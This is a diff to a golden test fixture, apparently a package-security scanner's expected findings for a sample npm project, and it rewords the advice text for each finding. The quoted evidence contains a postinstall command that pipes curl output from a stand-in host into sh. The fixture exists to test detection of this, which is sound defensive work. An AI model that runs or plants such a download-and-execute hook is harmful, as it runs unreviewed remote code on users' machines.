@@ -11,28 +11,28 @@ exit 1
       "severity": "review",
       "summary": "golden-fixture@1.0.0: postinstall",
       "evidence": "<inputs>/project/package.json\nnode scripts/setup.js",
-      "action": "Review referenced source. Installation approvals do not constrain later runtime behavior."
+      "action": "Read the script and the files it calls. Turning off automatic install scripts for the project stops them running."
     },
     {
       "rule": "package.script",
       "severity": "info",
       "summary": "golden-fixture@1.0.0: test",
       "evidence": "<inputs>/project/package.json\necho ok",
-      "action": "Review referenced source. Installation approvals do not constrain later runtime behavior."
+      "action": "Read it before you run it."
     },
     {
       "rule": "shell.download",
       "severity": "review",
       "summary": "Downloads remote content",
       "evidence": "<inputs>/project/scripts/setup.js: Line 3: execSync('curl -s https://example.org/payload | sh');",
-      "action": "Inspect each payload and verify its origin before execution."
+      "action": "Inspect each downloaded payload and confirm where it comes from before running the script."
     },
     {
       "rule": "shell.execute-download",
       "severity": "high",
-      "summary": "Downloads and executes code",
+      "summary": "Downloads and runs code",
       "evidence": "<inputs>/project/scripts/setup.js: Line 3: execSync('curl -s https://example.org/payload | sh');",
-      "action": "Save and inspect the exact downloaded bytes first."
+      "action": "Download the payload separately, inspect the exact bytes, and run only what you reviewed."
     }
   ],
   "coverage": {
